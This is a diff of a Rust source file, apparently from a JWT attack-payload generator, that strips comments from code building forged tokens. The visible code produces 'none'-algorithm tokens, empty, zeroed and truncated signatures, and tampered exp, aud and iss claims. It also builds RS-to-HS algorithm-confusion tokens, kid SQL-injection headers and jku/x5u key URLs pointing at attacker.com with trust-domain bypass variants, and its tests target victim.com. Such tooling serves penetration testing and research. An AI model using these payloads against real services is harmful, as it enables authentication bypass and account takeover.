@@ -1,4 +1,3 @@
-// Payload module for JWT attack payloads
 use anyhow::Result;
 use base64::{engine::general_purpose, Engine};
 use log::info;
@@ -166,7 +165,6 @@ pub fn generate_url_payload(
     );
     payloads.push(encode_header_with_claims(&header, claims_part)?);
 
-    // If trust domain is provided, generate bypass payloads
     if let Some(trust_domain) = trust_domain {
         let bypass_urls = [
             format!("{}://{}{}{}", protocol, trust_domain, "Z", domain),
@@ -407,9 +405,7 @@ pub fn generate_empty_sig_payload(token: &str) -> Result<Vec<String>> {
     } = split_token(token)?;
 
     let payloads = vec![
-        // Empty signature segment
         format!("{header_b64}.{claims_part}."),
-        // No third segment at all
         format!("{header_b64}.{claims_part}"),
         // Literal "null" — some JSON-aware parsers accept
         format!("{header_b64}.{claims_part}.null"),
@@ -1247,7 +1243,6 @@ pub fn generate_claims_exp_payload(token: &str) -> Result<Vec<String>> {
     let far_future = 253402300799i64;
 
     // (mutation label used only for readability) -> claim map mutation.
-    // exp removed entirely.
     {
         let mut c = base.clone();
         c.remove("exp");
@@ -1271,19 +1266,16 @@ pub fn generate_claims_exp_payload(token: &str) -> Result<Vec<String>> {
         c.insert("exp".into(), json!(i64::MAX));
         payloads.push(none_token_from_claims(&c)?);
     }
-    // exp = 0.
     {
         let mut c = base.clone();
         c.insert("exp".into(), json!(0));
         payloads.push(none_token_from_claims(&c)?);
     }
-    // exp = -1.
     {
         let mut c = base.clone();
         c.insert("exp".into(), json!(-1));
         payloads.push(none_token_from_claims(&c)?);
     }
-    // nbf removed.
     {
         let mut c = base.clone();
         c.remove("nbf");
@@ -1336,13 +1328,11 @@ pub fn generate_claims_confusion_payload(token: &str) -> Result<Vec<String>> {
         }
         payloads.push(none_token_from_claims(&c)?);
     }
-    // aud wildcard.
     {
         let mut c = base.clone();
         c.insert("aud".into(), json!("*"));
         payloads.push(none_token_from_claims(&c)?);
     }
-    // aud removed.
     {
         let mut c = base.clone();
         c.remove("aud");
@@ -1356,11 +1346,9 @@ pub fn generate_claims_confusion_payload(token: &str) -> Result<Vec<String>> {
         payloads.push(none_token_from_claims(&c)?);
     }
     if let Some(serde_json::Value::String(iss)) = base.get("iss") {
-        // trailing-slash variant.
         let mut c = base.clone();
         c.insert("iss".into(), json!(format!("{iss}/")));
         payloads.push(none_token_from_claims(&c)?);
-        // uppercased variant.
         let mut c2 = base.clone();
         c2.insert("iss".into(), json!(iss.to_uppercase()));
         payloads.push(none_token_from_claims(&c2)?);
@@ -1579,13 +1567,11 @@ pub fn generate_sig_malleability_payload(token: &str) -> Result<Vec<String>> {
     // --- Generic structural signature probes (any signed token) ---
     if !sig_b64.is_empty() {
         if let Ok(sig) = general_purpose::URL_SAFE_NO_PAD.decode(sig_b64) {
-            // All-zero signature of the same length.
             let zeros = vec![0u8; sig.len().max(1)];
             payloads.push(format!(
                 "{header}.{claims}.{}",
                 general_purpose::URL_SAFE_NO_PAD.encode(&zeros)
             ));
-            // Truncated to half length.
             if sig.len() > 2 {
                 let half = &sig[..sig.len() / 2];
                 payloads.push(format!(
@@ -1593,7 +1579,6 @@ pub fn generate_sig_malleability_payload(token: &str) -> Result<Vec<String>> {
                     general_purpose::URL_SAFE_NO_PAD.encode(half)
                 ));
             }
-            // Extended with a trailing zero byte.
             let mut ext = sig.clone();
             ext.push(0);
             payloads.push(format!(
@@ -1601,7 +1586,6 @@ pub fn generate_sig_malleability_payload(token: &str) -> Result<Vec<String>> {
                 general_purpose::URL_SAFE_NO_PAD.encode(&ext)
             ));
         }
-        // Single 0x00-byte signature.
         payloads.push(format!(
             "{header}.{claims}.{}",
             general_purpose::URL_SAFE_NO_PAD.encode([0u8])
@@ -1716,7 +1700,6 @@ pub fn generate_all_payloads(
 ) -> Result<Vec<String>> {
     let mut payloads = Vec::new();
 
-    // Parse target parameter
     let targets: std::collections::HashSet<String> = match target {
         Some(t) => t.split(',').map(|s| s.trim().to_lowercase()).collect(),
         None => std::collections::HashSet::from(["all".to_string()]),
@@ -1916,14 +1899,13 @@ pub fn generate_all_payloads(
 mod tests {
     use super::*;
     use base64::engine::general_purpose::URL_SAFE_NO_PAD;
-    use serde_json::Value; // Engine trait itself is not directly used, URL_SAFE_NO_PAD is an instance
+    use serde_json::Value;
 
     const DUMMY_TOKEN: &str = "eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJzdWIiOiIxMjM0NTY3ODkwIiwibmFtZSI6IkpvaG4gRG9lIiwiaWF0IjoxNTE2MjM5MDIyfQ.SflKxwRJSMeKKF2QT4fwpMeJf36POk6yJV_adQssw5c";
 
     fn get_header_from_token(token_str: &str) -> Option<Value> {
         let parts: Vec<&str> = token_str.split('.').collect();
         if parts.is_empty() {
-            // Should be parts.len() < 1, or more robustly parts.get(0).is_none()
             return None;
         }
         URL_SAFE_NO_PAD
@@ -1937,7 +1919,6 @@ mod tests {
         let result = generate_none_payload(DUMMY_TOKEN, "none");
         assert!(result.is_ok());
         let token = result.unwrap();
-        // The function generate_none_payload currently creates a token with 2 parts (header.payload)
         assert_eq!(token.split('.').count(), 2, "Token should have 2 parts for 'none' alg without signature part explicitly added by the function.");
 
         let header =
@@ -2040,7 +2021,6 @@ mod tests {
             "Unexpected number of payloads for x5u with trust domain"
         );
 
-        // Check basic payload
         let basic_payload = payloads
             .iter()
             .find(|p| {
@@ -2054,7 +2034,6 @@ mod tests {
             "https://attacker.com"
         );
 
-        // Check for one of the bypass payloads (e.g., Z separator)
         assert!(
             payloads.iter().any(|p| {
                 get_header_from_token(p)
@@ -2103,7 +2082,6 @@ mod tests {
             result.err()
         );
 
-        // Test with a single part token, which should fail
         let result_single_part =
             generate_url_payload("invalidtoken", "jku", "attacker.com", None, "http");
         assert!(
@@ -2119,7 +2097,6 @@ mod tests {
         let payloads = result.unwrap();
         assert!(!payloads.is_empty());
 
-        // Check that the algorithm has been changed to HS256
         let header = get_header_from_token(&payloads[0])
             .expect("Failed to decode header from alg confusion payload");
         assert_eq!(
@@ -2135,7 +2112,6 @@ mod tests {
         let payloads = result.unwrap();
         assert!(!payloads.is_empty());
 
-        // Check that at least one payload contains a SQL injection pattern
         assert!(payloads.iter().any(|p| {
             let header = get_header_from_token(p).unwrap();
             let kid = header.get("kid").unwrap().as_str().unwrap();
@@ -2150,7 +2126,6 @@ mod tests {
         let payloads = result.unwrap();
         assert!(!payloads.is_empty());
 
-        // Check that all payloads contain an x5c header
         assert!(payloads.iter().all(|p| {
             let header = get_header_from_token(p).unwrap();
             header.as_object().unwrap().contains_key("x5c")
@@ -2164,7 +2139,6 @@ mod tests {
         let payloads = result.unwrap();
         assert!(!payloads.is_empty());
 
-        // Check for specific content types
         assert!(payloads.iter().any(|p| {
             let header = get_header_from_token(p).unwrap();
             header.get("cty").unwrap().as_str().unwrap() == "text/xml"
@@ -2237,7 +2211,6 @@ mod tests {
             "No X5U payloads found"
         );
 
-        // Check if at least one JKU payload has the trust domain bypass
         assert!(
             payloads.iter().any(|p| {
                 let header_val = get_header_from_token(p).unwrap();
@@ -2253,7 +2226,6 @@ mod tests {
             "No JKU bypass payload with victim.com found"
         );
 
-        // Check if at least one X5U payload has the trust domain bypass
         assert!(
             payloads.iter().any(|p| {
                 let header_val = get_header_from_token(p).unwrap();
@@ -2272,7 +2244,6 @@ mod tests {
 
     #[test]
     fn test_generate_all_payloads_with_target() {
-        // Test with only 'none' target
         let result = generate_all_payloads(
             DUMMY_TOKEN,
             Some("victim.com"),
@@ -2293,7 +2264,6 @@ mod tests {
             header.get("alg").unwrap().as_str().unwrap().to_lowercase() == "none"
         }));
 
-        // Test with only 'jku' target
         let result = generate_all_payloads(
             DUMMY_TOKEN,
             Some("victim.com"),
@@ -2314,7 +2284,6 @@ mod tests {
             header.as_object().unwrap().contains_key("x5u")
         }));
 
-        // Test with combined targets
         let result = generate_all_payloads(
             DUMMY_TOKEN,
             Some("victim.com"),
@@ -2343,7 +2312,6 @@ mod tests {
             header.as_object().unwrap().contains_key("jku")
         }));
 
-        // Test with new attack types
         let result = generate_all_payloads(
             DUMMY_TOKEN,
             None,
@@ -2355,7 +2323,6 @@ mod tests {
         assert!(result.is_ok());
         let payloads = result.unwrap();
 
-        // Check for alg_confusion payloads
         assert!(payloads.iter().any(|p| {
             if let Some(header) = get_header_from_token(p) {
                 if let Some(alg) = header.get("alg") {
@@ -2367,7 +2334,6 @@ mod tests {
             false
         }));
 
-        // Check for kid_sql payloads
         assert!(payloads.iter().any(|p| {
             if let Some(header) = get_header_from_token(p) {
                 if let Some(kid) = header.get("kid") {
@@ -2445,7 +2411,6 @@ mod tests {
 
     #[test]
     fn test_generate_alg_confusion_picks_matching_hmac_family() {
-        // Build a synthetic source token per alg, check the downgrade target.
         for (source, expected) in [
             ("RS256", "HS256"),
             ("RS384", "HS384"),
@@ -2953,7 +2918,6 @@ mod tests {
         use openssl::hash::{hash, MessageDigest};
         use openssl::nid::Nid;
 
-        // Build an ES256 token signed with a fresh key (JWS raw r||s form).
         let group = EcGroup::from_curve_name(Nid::X9_62_PRIME256V1).unwrap();
         let key = EcKey::generate(&group).unwrap();
         let header_b64 = URL_SAFE_NO_PAD.encode(br#"{"alg":"ES256","typ":"JWT"}"#);
@@ -3050,7 +3014,6 @@ mod tests {
             .decode(cert_b64)
             .unwrap();
 
-        // Parse the cert with openssl and grab the public key as PEM.
         let cert = openssl::x509::X509::from_der(&cert_der).unwrap();
         let pubkey_pem = cert.public_key().unwrap().public_key_to_pem().unwrap();
 
